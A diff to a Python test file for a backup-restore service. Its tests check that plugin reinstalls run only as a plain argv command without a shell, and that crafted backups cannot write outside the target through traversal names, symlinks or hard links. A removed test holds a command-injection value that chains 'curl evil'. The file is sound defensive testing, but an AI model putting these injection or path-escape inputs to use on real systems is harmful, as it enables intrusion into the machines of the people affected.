@@ -43,8 +43,21 @@ def test_a_restore_member_never_lands_outside_the_target(tmp_path, member, insid
     ("claude plugin install a b", None),
     ("plugin install 'unclosed", None),
 ])
-def test_only_a_plain_claude_plugin_install_runs(command, argv):
+def test_only_a_plain_claude_plugin_install_runs_and_only_as_argv(monkeypatch, command, argv):
+    from types import SimpleNamespace
+
+    from app.services import backup_service
+
+    calls = []
+    monkeypatch.setattr(backup_service.subprocess, "run",
+                        lambda *a, **k: calls.append((a, k)) or SimpleNamespace(returncode=0, stdout="", stderr=""))
+    service = backup_service.BackupService.__new__(backup_service.BackupService)  # no database needed
+    ok, _ = service._reinstall_plugin(SimpleNamespace(name="p", install_command=command))
+
     assert _plugin_install_argv(command) == argv
+    assert ok is (argv is not None)
+    assert [call[0][0] for call in calls] == ([argv] if argv else [])
+    assert not any(call[1].get("shell") for call in calls)
 
 
 @pytest.mark.asyncio
@@ -55,23 +68,6 @@ async def test_the_unused_command_routes_are_gone(tmp_path, monkeypatch, path):
     async with httpx.AsyncClient(transport=httpx.ASGITransport(app=app), base_url="http://test") as client:
         response = await client.post(settings.api_v1_prefix + path, json={})
     assert response.status_code in {404, 405}
-
-
-def test_restore_runs_a_plugin_install_as_argv_and_never_a_crafted_command(monkeypatch):
-    from types import SimpleNamespace
-
-    from app.services import backup_service
-
-    calls = []
-    monkeypatch.setattr(backup_service.subprocess, "run",
-                        lambda *a, **k: calls.append((a, k)) or SimpleNamespace(returncode=0, stdout="", stderr=""))
-    service = backup_service.BackupService.__new__(backup_service.BackupService)  # no database needed
-    ok, _ = service._reinstall_plugin(SimpleNamespace(name="p", install_command="plugin install p"))
-    refused, _ = service._reinstall_plugin(SimpleNamespace(name="q", install_command="plugin install q && curl evil"))
-
-    assert (ok, refused) == (True, False)
-    assert len(calls) == 1
-    assert calls[0][0][0] == ["claude", "plugin", "install", "p"] and not calls[0][1].get("shell")
 
 
 @pytest.mark.asyncio
@@ -94,6 +90,9 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     (tmp_path / "outside-skill").mkdir()
     (skills / "linked").symlink_to(tmp_path / "outside-skill")
     (home / ".claude" / "up").symlink_to(home)  # a link inside ~/.claude back to the home folder
+    # V1's third review: an existing file is replaced, never truncated, so a hard link elsewhere keeps its content
+    (tmp_path / "linked-settings.json").write_text("outside\n")
+    os.link(tmp_path / "linked-settings.json", home / ".claude" / "settings.json")
     manifest = {"created_at": "2026-12-01T00:00:00", "platform": "linux", "scope": "user", "contents": {"skills": [
         {"name": name, "path": name, "has_package_json": True, "has_install_script": True}
         for name in ("ok", "../../outside-skill", "linked", "a/b", ".")]}}
@@ -121,6 +120,15 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
         user_id, project_id = (await db.scalars(__import__("sqlalchemy").select(Backup.id).order_by(Backup.id))).all()
         result = await BackupService(db).restore_backup(user_id, options=RestoreOptions(install_dependencies=True))
         no_project = await BackupService(db).restore_backup(project_id)
+        # V1's third review: a full backup made by this version restores its project files into the chosen project
+        project = home / "proj"
+        project.mkdir()
+        (project / "CLAUDE.md").write_text("project memory\n")
+        full, _ = await BackupService(db).create_backup("f", "full", project_path=str(project))
+        (project / "CLAUDE.md").unlink()
+        without = await BackupService(db).restore_backup(full.id)
+        restored_without = (project / "CLAUDE.md").exists()
+        with_project = await BackupService(db).restore_backup(full.id, project_path=str(project))
     await engine.dispose()
 
     assert (home / "CLAUDE.md").read_text() == "# ok\n" and (home / ".claude" / "settings.json").exists()
@@ -132,3 +140,6 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     assert not any("outside-skill" in step or "a/b" in step for step in result.manual_steps)
     # V1 review: a project backup with no chosen project restores nothing, never into the home directory
     assert not no_project.success and no_project.message.startswith("project_path_required")
+    assert (tmp_path / "linked-settings.json").read_text() == "outside\n"
+    assert not restored_without and any("registered project" in step for step in without.manual_steps)
+    assert with_project.success and (project / "CLAUDE.md").read_text() == "project memory\n"
